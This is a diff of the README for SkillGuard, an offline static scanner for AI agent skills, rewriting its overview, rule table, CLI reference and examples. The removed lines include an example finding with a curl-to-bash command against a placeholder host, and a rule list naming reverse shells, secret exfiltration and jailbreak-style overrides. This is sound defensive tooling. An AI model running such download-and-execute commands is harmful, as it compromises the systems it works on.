@@ -4,177 +4,121 @@
 
 # SkillGuard
 
-**Offline static analysis for AI agent skills.**
+**Inspect before you trust.**
 
-Review a skill before you install it. SkillGuard reads its instructions, scripts and configuration without running them. It flags suspicious patterns, explains each finding and reports any gaps in coverage.
+Offline, explainable security and quality auditing for AI agent skills.
 
-[![License: MIT](https://img.shields.io/badge/license-MIT-65d6b4?style=for-the-badge)](LICENSE)
-[![Node.js](https://img.shields.io/badge/Node.js-18%2B-339933?style=for-the-badge&logo=node.js&logoColor=white)](https://nodejs.org/)
-[![Zero dependencies](https://img.shields.io/badge/runtime%20dependencies-0-4f9bdb?style=for-the-badge)](package.json)
-[![CI](https://img.shields.io/github/actions/workflow/status/Khayom1/SkillGuard/ci.yml?branch=main&style=for-the-badge&label=CI)](https://github.com/Khayom1/SkillGuard/actions/workflows/ci.yml)
-[![Source version](https://img.shields.io/badge/source-0.3.0-blue?style=for-the-badge)](CHANGELOG.md)
+Review a skill's instructions, scripts, configuration and supporting files before installing it. SkillGuard examines the bundle without executing its contents, flags recognizable risks, and tells you when its inspection is incomplete.
 
-**Offline-first · Explainable · CI-native · Zero runtime dependencies · Never executes scanned content**
+[![MIT License](https://img.shields.io/badge/license-MIT-65d6b4?style=flat-square)](LICENSE)
+[![Node.js 18+](https://img.shields.io/badge/Node.js-18%2B-339933?style=flat-square)](package.json)
+[![Zero runtime dependencies](https://img.shields.io/badge/runtime%20dependencies-0-4f9bdb?style=flat-square)](package.json)
+[![CI](https://img.shields.io/github/actions/workflow/status/Khayom1/SkillGuard/ci.yml?branch=main&style=flat-square&label=CI)](https://github.com/Khayom1/SkillGuard/actions/workflows/ci.yml)
+[![Source version 0.3.0](https://img.shields.io/badge/source-0.3.0-blue?style=flat-square)](CHANGELOG.md)
 
-[Quick Start](#quick-start) · [Detection Coverage](#detection-coverage) · [GitHub Action](#github-action) · [Integrity Lock](#integrity-lock) · [Threat Model](docs/THREAT_MODEL.md) · [Architecture](docs/architecture.md) · [Changelog](CHANGELOG.md)
+[Quick start](#quick-start) · [Features](#features) · [Reports](#reports) · [GitHub Action](#github-action) · [Integrity](#integrity) · [Documentation](#documentation)
 
 </div>
 
 ---
 
+## Why SkillGuard?
+
+AI agent skills are more than documentation. They can contain instructions, executable scripts and configuration that influence what an agent does. A review of the skill bundle before installation helps make that trust decision deliberate.
+
+| Private by default | Transparent by design | Built for review |
+| --- | --- | --- |
+| The core scanner needs no API key, network access or runtime dependencies. | Findings identify a rule, severity, source location and reason. | Human-readable and machine-readable reports, CI thresholds and integrity verification. |
+
+**SkillGuard never runs, imports or evaluates the skill content it scans.** It is a heuristic security control, not proof that a skill is safe.
+
 ## Quick start
 
-Use the source checkout with Node.js 18 or newer. No global install, API key or dependency download is needed to try the example.
+Use the reviewed [Khayom1/SkillGuard source checkout](https://github.com/Khayom1/SkillGuard). Node.js 22 with current security updates is recommended for new users; the package declares Node.js 18 or newer as its minimum. No package installation is needed for this example.
 
 ```bash
 git clone https://github.com/Khayom1/SkillGuard.git
 cd SkillGuard
 git rev-parse HEAD
 node src/cli.js --version
-node src/cli.js examples/safe-skill --format json
+node src/cli.js examples/safe-skill --no-color
 ```
 
-For the [included example](examples/safe-skill/SKILL.md), expect exit code `0` and these fields in `summary`: `filesScanned: 1`, `complete: true`, `skipped: 0`, `findings: 0`. This checks the CLI, not the safety of other skills.
-
-**Source status:** `skillguard-ai` is the package name in [package.json](package.json). The CLI reports its source version, currently `0.3.0`. The checkout also contains [unreleased changes](CHANGELOG.md#unreleased), so include the commit SHA when reporting results. A source version does not establish a [GitHub release](https://github.com/Khayom1/SkillGuard/releases) or an npm publication.
-
-## Why SkillGuard exists
-
-Modern AI agents load skills as high-trust instruction and code bundles. A skill is not merely a `SKILL.md` file. It may contain shell scripts, helper modules, configuration, reference material, and lifecycle hooks that run with the agent’s privileges.
-
-Risks that commonly appear in unaudited skills include:
-
-- Prompt-injection and instruction-override payloads
-- Hard-coded credentials and private keys
-- Download-and-execute chains (single-line and multi-stage)
-- Reverse shells and destructive filesystem operations
-- MCP / tool configs that grant shell or network power
-- Homoglyph Unicode that disguises instructions
-- Unverified remote package installs
-
-SkillGuard treats the entire bundle as the unit of analysis. It performs bounded, offline static inspection and produces actionable, reviewable findings.
-
-## Core guarantees
-
-| Guarantee | Implementation |
-|-----------|----------------|
-| Never executes untrusted content | Scanned scripts and skills are never run, imported, or evaluated |
-| Offline by default | No network requests, no API keys, no telemetry in the core scanner |
-| Bounded analysis | Explicit limits on files, bytes, directories, and depth |
-| Fail-closed incompleteness | Skipped items are reported; default exit status reflects incomplete coverage |
-| Explainable results | Every finding carries a stable rule ID, severity, location, and reason |
-| Integrity verification | SHA-256 locks with permission-mode snapshots |
-
-These constraints are non-negotiable design principles, not optional features.
-
-## How it works
-
-1. **Discover** — Walk the target path under strict file, size, directory, and depth limits.
-2. **Inspect safely** — Read supported text and code files via verified file descriptors; perform bounded decoding of selected encodings.
-3. **Evaluate** — Apply layered checks: line heuristics, encoded payloads, multi-stage chains, MCP/tool config, Unicode/homoglyphs.
-4. **Explain** — Emit findings with rule ID, severity, file, line, and concise rationale.
-5. **Integrate** — Produce text, JSON, or SARIF 2.1.0 output; enforce thresholds via CLI or GitHub Action.
-6. **Verify** — Create and later validate a SHA-256 integrity lock of the reviewed bundle.
-
-## Detection coverage
-
-The source tree includes **22 rule families** (SG001–SG022).
-
-| Rule   | Severity  | Detection |
-|--------|-----------|-----------|
-| SG001  | High      | Zero-width, bidirectional and unexpected control characters |
-| SG002  | Medium    | Missing or invalid Agent Skills frontmatter fields |
-| SG003  | High      | Instruction overrides and jailbreak-style role changes |
-| SG004  | High      | Requests to reveal private prompts, tokens or environment secrets |
-| SG005  | Critical  | Provider credentials, API tokens and private-key patterns |
-| SG006  | Critical  | Remote download piped into a shell, interpreter or PowerShell IEX |
-| SG007  | Critical  | Destructive disk and recursive-delete commands |
-| SG008  | High      | Startup, service, scheduled-task and autorun persistence |
-| SG009  | High      | References to credential stores and private-key locations |
-| SG010  | High      | Encoded content passed to dynamic code execution |
-| SG011  | Critical  | Secret access combined with network transfer; webhook exfil endpoints |
-| SG012  | Medium    | Broad privilege requests and unsafe filesystem permissions |
-| SG013  | High      | Encoded payloads that decode to recognizable risky behavior |
-| SG014  | Medium    | Frontmatter pre-authorizing shell or command tools |
-| SG015  | Medium    | Agent lifecycle hooks paired with automatic commands |
-| SG016  | Critical  | Reverse shells, netcat listeners, remote interactive access |
-| SG017  | High      | `eval`/`exec`, Python `shell=True`, PowerShell `Invoke-Expression` |
-| SG018  | Critical  | Multi-stage download then execute across nearby lines |
-| SG019  | High      | Dangerous MCP / agent tool declarations |
-| SG020  | High      | Homoglyph token: Latin letters mixed with lookalike characters inside one word |
-| SG021  | High      | Unverified remote package installs (pip/npm from URL) |
-| SG022  | High      | Env/secret-like value flowing to a network or execution sink (JS/TS/Python) |
-
-Full rule reference: [docs/rules.md](docs/rules.md).
-
-### Scoring
-
-The numeric score starts at 100 and subtracts weighted points by severity (critical −35, high −20, medium −9, low −3). The score is a prioritization aid only. It is **not** a probability, confidence value, or safety certification.
-
-## Using the CLI
-
-The following examples use `skillguard`. Replace it with `node src/cli.js` from the repository root, or optionally install the reviewed checkout globally with `npm install -g .`.
-
-Scan a single skill:
-
-```bash
-skillguard ./my-skill
-```
-
-Scan a directory of skills:
-
-```bash
-skillguard ./skills
-```
-
-Machine-readable output:
-
-```bash
-skillguard ./skills --format markdown --output review.md
-skillguard ./skills --format json --output report.json
-skillguard ./skills --format sarif --output skillguard.sarif
-```
-
-Output paths are checked against scan inputs. A report or baseline cannot replace a scanned file, custom rule pack, baseline input, or integrity lock; use a separate destination. The lock command reserves `.skillguard.lock.json` for its own output.
-
-Integrity pin and verification:
-
-```bash
-skillguard lock ./my-skill
-skillguard verify ./my-skill
-```
-
-No API key. No runtime dependencies. No network access required for scanning.
-
-## Custom rule packs
-
-Load an offline JSON rule pack with `skillguard ./my-skill --pack ./packs/example-extra.json`. A pack is limited to 2 MiB and 50 rules; up to 10 packs and 100 combined rules may be loaded. Patterns are limited to 512 characters each and 16 KiB in total. Rule IDs must be unique and cannot reuse built-in IDs. Only unique `i`, `m`, `s`, and `u` flags are supported; stateful flags, lookarounds, backreferences, nested quantified groups, quantified alternations, and multiple unbounded quantifiers are rejected. These restrictions reduce common regex backtracking risks but do not prove every accepted expression is linear-time. See [rule authoring](docs/rule-authoring.md).
-
-## Example report
-
-Illustrative output (not a scan of a third-party skill):
+Expected output for the [bundled benign example](examples/safe-skill/SKILL.md), shown here from source version 0.3.0:
 
 ```text
 SkillGuard Security audit
-25/100  Grade F  ·  4 files  ·  3 findings
-Critical 1  High 2  Medium 0  Low 0
+100/100  Grade A  ·  1 files  ·  0 findings
+Critical 0  High 0  Medium 0  Low 0  ·  0 skipped  ·  complete
 
-CRITICAL SG006 scripts/setup.sh:12
-  Downloads remote content and immediately pipes it to a shell.
-  curl https://example.invalid/install.sh | bash
+No findings matched SkillGuard rules.
 
-HIGH SG003 SKILL.md:18
-  Prompt-injection style instruction override detected.
-
-HIGH SG001 SKILL.md:24
-  Hidden or control character detected (U+202E).
+Note: SkillGuard is rule-based static analysis, not proof that a skill is safe or malicious.
 ```
 
-Every finding is designed for human review: stable identifier, severity, precise location, and explanation.
+The example exits with code 0. It demonstrates the scanner, not a guarantee about other skills.
+
+**Distribution status:** `skillguard-ai` is the package name in [package.json](package.json). Source version 0.3.0 includes [unreleased changes](CHANGELOG.md#unreleased); version output does not establish an npm publication or a GitHub release. Record your checkout SHA with any reported results. Examples here use the source command. The bare `skillguard` command applies only after installing this reviewed checkout; similarly named packages or executables are not a substitute. Run `node src/cli.js --help` from the checkout. Help examples use the installed command name; replace it with `node src/cli.js` when working directly from source.
+
+## Features
+
+| Capability | What it means |
+| --- | --- |
+| Bundle inspection | Inspect an explicitly selected local file, directory or supported ZIP archive. ZIP handling is bounded and does not extract files to disk. |
+| 22 built-in rule families | Review recognizable instruction override, risky permission, Unicode, metadata, unsafe command and supply-chain patterns. See the [rule reference](docs/rules.md). |
+| Coverage reporting | Skipped inputs and truncated analysis appear in the report. Limits on files, bytes, directories, entries, depth and findings bound the work. |
+| Review controls | Choose a severity threshold, use an independently reviewed baseline, or load bounded offline custom rule packs. |
+| Report formats | Terminal text, Markdown, JSON and SARIF 2.1.0. |
+| Local integrity checks | Record SHA-256 file digests and permission modes; identify files added, removed or changed since review. |
+| Developer integration | A GitHub Action, Node.js API and documented local integrations. |
+
+## Reports
+
+Use the same benign example to explore report formats or inspect the available options:
+
+```bash
+node src/cli.js examples/safe-skill --format json
+node src/cli.js examples/safe-skill --format markdown
+node src/cli.js examples/safe-skill --format sarif
+node src/cli.js --help
+```
+
+The JSON example returns these selected summary fields:
+
+```json
+{
+  "summary": {
+    "filesScanned": 1,
+    "complete": true,
+    "skipped": 0,
+    "findings": 0
+  }
+}
+```
+
+This is an excerpt, not the complete report. A full report also includes findings, scan limits and provenance. The score is a prioritization aid, not a security probability.
+
+| Scan exit code | Meaning |
+| --- | --- |
+| `0` | No finding meets the selected failure threshold and no disallowed incompleteness occurred. |
+| `1` | At least one finding meets the failure threshold. |
+| `2` | An invalid argument, scan/report error or incomplete scan prevented normal success. |
+
+The default failure threshold is `high`. A skipped input makes the scan incomplete by default. An explicit `--allow-skipped` can permit success for reviewed omissions, but the report still records incompleteness; analysis truncation still fails. Baseline creation rejects incomplete and truncated scans.
+
+The `--output FILE` option saves reports to a separate destination instead of stdout. It cannot overwrite a scanned input or reserved artifact. For example, from the source root:
+
+```bash
+node src/cli.js examples/safe-skill --format json --output review.json
+```
+
+A relative output path starts from your current working directory, not the scanned directory. A successful scan of this example writes the file without a separate confirmation on stdout. Choose a fresh filename to preserve an earlier report. See [advanced features](docs/advanced.md) for review baselines, custom packs and scan limits.
+
+**Languages:** Command-line help and human-readable reports are currently in English. A [Spanish quickstart for the source checkout](https://github.com/Khayom1/SkillGuard/blob/85db34e80b68649b888032a632ae4a2ae1eb2765/QUICKSTART.es.md) explains the existing English CLI and bundled example. It is a guide, not a translated CLI or a promise that the guide is included in the npm package. Additional human-facing translations are planned; machine-readable rule identifiers and report fields remain canonical.
 
 ## GitHub Action
 
-Enforce skill security checks on pull requests and pushes.
+Add a workflow to a repository of skills to review changes automatically. The example below pins SkillGuard to a specific reviewed source revision; review that revision before adopting it.
 
 ```yaml
 name: Skill security
@@ -192,106 +136,52 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - uses: Khayom1/SkillGuard@main
+      - uses: Khayom1/SkillGuard@97bb9e1cfe8123ee5e260b0098bbe655041fac99
         with:
           path: ./skills
           fail-on: high
 ```
 
-### Inputs
+After input validation, the Action writes the local SARIF report when the scan and report-file write can proceed, even if upload is disabled. It refuses existing workspace output targets; a validation or write error may leave no report. The optional Code Scanning upload needs explicit `upload-sarif: 'true'` and `security-events: write`. Review report contents and your repository's Code Scanning settings before enabling upload.
 
-| Input          | Default            | Purpose |
-|----------------|--------------------|---------|
-| `path`         | `.`                | Skill directory or file to scan |
-| `fail-on`      | `high`             | Severity threshold that fails the job |
-| `upload-sarif` | `false`            | Upload SARIF to GitHub Code Scanning |
-| `sarif-file`   | `skillguard.sarif` | Output path for the SARIF report |
+See [GitHub Action documentation](docs/github-action.md) for inputs, output destinations and production guidance.
 
-For Code Scanning upload, grant `security-events: write` and set `upload-sarif: 'true'`. For production, replace `@main` with a reviewed full commit SHA. See [docs/github-action.md](docs/github-action.md).
+## Integrity
 
-## Integrity lock
+A scan answers what the analyzer found **now**. An integrity lock answers whether the reviewed file set has changed **since then**.
 
-A scan describes the current content. An integrity lock answers a different question:
+SkillGuard's `lock` and `verify` commands record and compare regular-file SHA-256 digests and permission modes within the configured limits. Symbolic links are not followed; incomplete lock creation is rejected. Use integrity verification before installation or deployment after independent review. An unsigned lock is not an authenticated attestation.
 
-> Is this still the exact bundle that was reviewed?
+## Verification and limitations
 
-```bash
-skillguard lock ./my-skill
-skillguard verify ./my-skill
-```
+The [CI run for source revision `97bb9e1`](https://github.com/Khayom1/SkillGuard/actions/runs/51229104045) completed all nine Node.js 18, 20 and 22 jobs across Linux, Windows and macOS. This is hosted test evidence for that revision, not a claim that every environment or skill is supported.
 
-The lock records SHA-256 digests and permission modes for regular files under configured limits. Verification reports changed, added, and missing files.
+See the [benchmark guide](docs/benchmark.md) for synthetic regression checks and the [release checklist](docs/release.md) for artifact verification. Synthetic cases are not evidence of real-world detection accuracy.
 
-- Symbolic links are not followed.
-- Lock creation aborts if an item cannot be safely included.
-- The `.git` metadata directory is excluded.
-- Commit `.skillguard.lock.json` beside the skill or retain it in your release process.
+A clean report does **not** prove a skill is safe. The scanner's bounded static heuristics can produce false positives and miss risks. It is not an execution sandbox, antivirus engine, formal verifier or safety certification. Human review and other security controls remain important.
 
-Run `verify` immediately before installation or deployment.
+## Documentation
 
-## CLI reference
+| Start here | Go deeper |
+| --- | --- |
+| [Architecture](docs/architecture.md) | [Threat model](docs/THREAT_MODEL.md) |
+| [Detection rules](docs/rules.md) | [Rule authoring](docs/rule-authoring.md) |
+| [Advanced features](docs/advanced.md) | [Developer integrations](docs/integrations.md) |
+| [GitHub Action](docs/github-action.md) | [Benchmark](docs/benchmark.md) |
+| [Release checklist](docs/release.md) | [Changelog](CHANGELOG.md) |
+| [Roadmap](docs/ROADMAP.md) | [Competitive landscape (2026-11-12 snapshot)](docs/competitive-landscape.md) |
 
-| Option                 | Default | Description |
-|------------------------|---------|-------------|
-| `--format text\|json\|sarif\|markdown` | `text`  | Report format |
-| `--output FILE`        | stdout  | Write report to a file |
-| `--fail-on LEVEL`      | `high`  | Exit non-zero at or above this severity |
-| `--max-files N`        | `5000`  | Maximum files inspected |
-| `--max-findings N`     | `10000` | Maximum findings across the scan (hard maximum `20000`) |
-| `--max-file-bytes N`   | `1048576` | Maximum bytes per file |
-| `--max-total-bytes N`  | `134217728` | Total bytes read across filesystem and ZIP scan inputs (hard maximum `536870912`) |
-| `--max-directories N`  | `10000` | Maximum directories visited |
-| `--max-entries N`      | `100000` | Maximum directory entries enumerated (hard maximum `1000000`) |
-| `--max-depth N`        | `40`    | Maximum traversal depth |
-| `--allow-skipped`      | off     | Permit success for skipped items only; never overrides analysis truncation |
-| `--no-color`           | off     | Disable terminal colors |
+The dated competition snapshot predates the current ZIP, Markdown and reviewed-baseline support. See **Features** and the advanced guide for current source capabilities.
 
-### Exit codes
+## Contributing
 
-| Code | Meaning |
-|------|---------|
-| `0`  | Complete scan below the selected threshold |
-| `1`  | Finding at or above the selected threshold |
-| `2`  | Invalid arguments, scan/report error, or incomplete scan |
+Contributions that make scans more explainable, reduce false positives, improve reproducibility or strengthen safe local operation are welcome.
 
-By default, any skipped item renders the scan incomplete (exit 2). Use `--allow-skipped` only after independent review of omissions; the report remains marked incomplete. Analysis also has a scan-wide finding ceiling (10,000 by default; 20,000 hard maximum), a 100,000-line per-file ceiling, and bounded SG022/custom-pack work. If any analysis budget is reached, JSON/text/Markdown/SARIF mark the report incomplete and the CLI exits 2 even with `--allow-skipped`. Baseline creation refuses every incomplete or truncated scan.
-
-## Development and verification
-
-From a source checkout, run:
-
-```bash
-npm run verify
-```
-
-This runs the Node.js tests, syntax checks, [synthetic benchmark](docs/benchmark.md) and an npm package dry run. The benchmark checks for regressions in known examples, not real-world accuracy. See [contributing](CONTRIBUTING.md) for review criteria and the [release checklist](docs/release.md) for package verification.
-
-## Threat model and limitations
-
-SkillGuard is a heuristic static analyzer. It is one control in a defense-in-depth process. It is not a sandbox, antivirus engine, formal verifier, or safety certification.
-
-A clean report does **not** prove that a skill is safe.
-
-See the full [Threat Model](docs/THREAT_MODEL.md), [Architecture](docs/architecture.md), [Rules](docs/rules.md), [Roadmap](docs/ROADMAP.md), and [Competitive Landscape](docs/competitive-landscape.md).
-
-## Design principles
-
-1. **Never execute untrusted content** — read-only inspection is the hard boundary.
-2. **Explain every alert** — stable rule ID, severity, and precise source location.
-3. **Remain local** — no telemetry, no API keys, no external scan submission by default.
-4. **Prefer precision** — detect concrete risky behavior, not merely alarming vocabulary.
-5. **Expose uncertainty** — heuristics are signals, never guarantees.
-
-## Security, support, and contributing
-
-- [Security Policy](SECURITY.md)
-- [Support](SUPPORT.md)
-- [Code of Conduct](CODE_OF_CONDUCT.md)
-- [Contributing Guide](CONTRIBUTING.md)
+Please read the [contributing guide](CONTRIBUTING.md) and [code of conduct](CODE_OF_CONDUCT.md). For vulnerabilities, follow the [security policy](SECURITY.md). See [support](SUPPORT.md) for help.
 
 ## License
 
-MIT License. See [LICENSE](LICENSE).
+SkillGuard is available under the [MIT License](LICENSE).
 
 ---
 
@@ -299,7 +189,7 @@ MIT License. See [LICENSE](LICENSE).
 
 Created and maintained by **[Khayom Abdurahmonov](https://github.com/Khayom1)** · [Authors](AUTHORS)
 
-[GitHub](https://github.com/Khayom1) · [Repository](https://github.com/Khayom1/SkillGuard) · [VEYROST](https://veyrost.com/) · [Profile](https://khayom1.github.io/Khayom1/)
+[Repository](https://github.com/Khayom1/SkillGuard) · [VEYROST](https://veyrost.com/) · [Profile](https://khayom1.github.io/Khayom1/)
 
 *Inspect the skill. Understand the risk. Keep control.*
 
